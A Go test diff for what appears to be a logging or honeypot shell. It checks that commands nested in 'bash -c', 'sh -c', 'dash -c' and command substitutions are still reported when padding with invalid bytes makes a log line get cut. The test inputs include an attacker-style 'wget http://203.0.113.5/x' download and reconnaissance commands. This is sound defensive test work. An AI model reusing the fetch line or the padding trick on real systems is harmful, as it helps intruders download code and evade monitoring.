@@ -322,3 +322,52 @@ func TestShellTabListIsBounded(t *testing.T) {
 		}
 	}
 }
+
+// The commands a child shell runs from -c text, or a substitution from
+// its text, are reported as their own when the report of the command
+// that holds them was cut: what the cut hid is reported. A line is at most
+// shellMaxLine bytes, so the report of its text is cut only when cleaning
+// makes it longer (a byte that is not UTF-8 is reported as U+FFFD, three
+// bytes). A short one is reported once, as its line.
+func TestShellCutLinesReportWhatTheyRun(t *testing.T) {
+	shortDelays(t, 0, 0, 30*time.Second)
+	junk := strings.Repeat("\xff", 200)
+	wget := "wget http://203.0.113.5/x"
+	for _, c := range []struct{ script, via string }{
+		{"bash -c 'true " + junk + "; " + wget + "'", "bash"},
+		{"sh -c 'true " + junk + "; " + wget + "'", "sh"},
+		{"dash -c 'true " + junk + "; " + wget + "'", "dash"},
+		{"echo $(true " + junk + "; " + wget + ")", "substitution"},
+		{"echo `true " + junk + "; " + wget + "`", "substitution"},
+	} {
+		_, _, _, events := runSplit(testShellEnv(t, "alice"), c.script, "")
+		cmds := onlyCommands(events)
+		got := commandTexts(events)
+		if len(got) != 3 || cmds[0].Detail["truncated"] != true || !strings.HasPrefix(got[1], "true ") || cmds[1].Detail["via"] != c.via ||
+			got[2] != wget || cmds[2].Detail["via"] != c.via || cmds[2].Detail["truncated"] != nil {
+			t.Errorf("%.12q: commands %q, %+v", c.script, got, cmds)
+		}
+	}
+	// The case as a reviewer wrote it: in an exec request a newline ends
+	// the line, quoted or not, and a line past shellMaxLine bytes is cut
+	// before it runs. The wget is a line of its own, reported as one.
+	comment := "#" + strings.Repeat("x", 519)
+	for _, sh := range []string{"bash", "sh", "dash"} {
+		_, _, _, events := runSplit(testShellEnv(t, "alice"), sh+" -c '"+comment+"\n"+wget+"'", "")
+		if got := commandTexts(events); len(got) != 2 || got[1] != wget+"'" {
+			t.Errorf("%s: %q", sh, got)
+		}
+	}
+	// Not cut: one report each, as typed.
+	_, _, _, events := runSplit(testShellEnv(t, "alice"), "bash -c 'id; uname'\necho $(whoami)\nsh <<EOF\nid\nEOF", "")
+	want := []string{"bash -c 'id; uname'", "echo $(whoami)", "sh <<EOF?id?EOF", "id"}
+	if got := commandTexts(events); fmt.Sprintf("%q", got) != fmt.Sprintf("%q", want) {
+		t.Errorf("short ones: %q, want %q", got, want)
+	}
+	// Counted in the session's reports.
+	many := strings.Repeat("bash -c 'true "+junk+strings.Repeat("; true", 15)+"'\n", 6)
+	_, _, _, events = runSplit(testShellEnv(t, "alice"), many, "")
+	if n := len(onlyCommands(events)); n != shellMaxCommands {
+		t.Errorf("%d commands reported", n)
+	}
+}
